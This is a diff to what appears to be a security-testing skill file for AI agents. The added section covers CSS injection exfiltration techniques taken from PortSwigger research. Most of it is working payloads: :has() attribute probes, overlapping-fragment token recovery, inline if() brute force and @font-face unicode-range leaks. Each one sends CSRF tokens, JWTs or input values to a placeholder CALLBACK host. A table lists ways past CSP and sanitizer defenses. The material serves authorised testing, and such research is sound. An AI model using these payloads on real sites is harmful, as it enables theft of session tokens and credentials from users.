@@ -142,8 +142,95 @@ Produce a class-specific note with the injection point, exfiltration method, ext
 
 Return to the owning [browser-client-security family](../../browser-client-security/SKILL.md), then always hand off to [triage validation](../../triage-validation/SKILL.md).
 
+## Advanced Techniques (PortSwigger Research 2024-2025)
+
+### Blind CSS Exfiltration via `:has()` Selector (Gareth Heyes, Jan 2024)
+
+The `:has()` relational pseudo-class enables exfiltration of hidden input values WITHOUT
+knowing the page's HTML structure. Unlike classic attribute selectors that require knowing
+the target element, `:has()` can probe any descendant.
+
+```css
+/* Blind extraction — probe any element's attribute value */
+:has(input[value^="a"]) { background: url(https://CALLBACK/a); }
+:has(input[value^="b"]) { background: url(https://CALLBACK/b); }
+
+/* Chain with type selectors for precision */
+form:has(input[name="csrf"][value^="ab"]) body { background: url(https://CALLBACK/ab); }
+
+/* Works even when the input is deeply nested or hidden */
+:has([data-token^="eyJ"]) { background: url(https://CALLBACK/jwt-detected); }
+```
+
+### Overlapping Fragment Recovery (PortSwigger 2024)
+
+Recover long tokens (up to 640+ characters) by extracting overlapping short fragments
+and stitching them together:
+
+```css
+/* Extract position 0-3 */
+input[value^="abcd"] { --p0: url(https://CALLBACK/0/abcd); }
+/* Extract position 2-5 (overlapping) */
+input[value*="cdef"] { --p2: url(https://CALLBACK/2/cdef); }
+/* Overlap "cd" links fragment 1 to fragment 2 */
+```
+
+### Inline Style `if()` Brute-Force (Gareth Heyes, 2025)
+
+Using CSS `if()` function (Chromium-based browsers) to brute-force attribute values
+via inline styles only — no `<style>` block needed:
+
+```html
+<!-- Inject into style= attribute context -->
+<div style="background: if(style(--x: attr(data-username type(<string>) ,'a')),
+  url(https://CALLBACK/a), none)">
+```
+
+### CSS Variable Exfiltration via Computed Styles
+
+```css
+/* Leak CSS custom properties set by the application */
+* { --stolen: var(--api-key); }
+body::after {
+  content: var(--stolen);
+  /* Trigger font-based measurement callback */
+}
+```
+
+### @font-face Unicode-Range Exfiltration
+
+```css
+/* Define fonts that only load for specific characters */
+@font-face {
+  font-family: probe-a;
+  src: url(https://CALLBACK/char-a);
+  unicode-range: U+0061; /* 'a' */
+}
+@font-face {
+  font-family: probe-b;
+  src: url(https://CALLBACK/char-b);
+  unicode-range: U+0062; /* 'b' */
+}
+/* Apply to target element — font loads = character present */
+input[name=csrf] {
+  font-family: probe-a, probe-b, probe-c /* ... */;
+}
+```
+
+### Defense Bypass Patterns
+
+| Defense | Bypass |
+|---|---|
+| `style-src 'self'` CSP | Inject into existing CSS file via param; use `@import` from same origin |
+| Sanitizer strips `url()` | Use `@font-face` unicode-range (font loads, not url background) |
+| `img-src` restricted | Use `@import` or `@font-face` (different CSP directive) |
+| Input length limited | Use `@import url(...)` to load full payload from external CSS |
+| Attribute value not in HTML | Use `:has()` to probe descendants; CSS variable leak for JS-set values |
+
 ## References
 
 - OWASP Web Security Testing Guide: https://owasp.org/www-project-web-security-testing-guide/
 - PortSwigger Web Security Academy: https://portswigger.net/web-security
+- PortSwigger Research, "Blind CSS Exfiltration" (Gareth Heyes, Jan 2024)
+- PortSwigger Research, "Smashing the token limit with overlapping fragments"
 - PayloadsAllTheThings CSS Injection: https://github.com/swisskyrepo/PayloadsAllTheThings/tree/master/CSS%20Injection
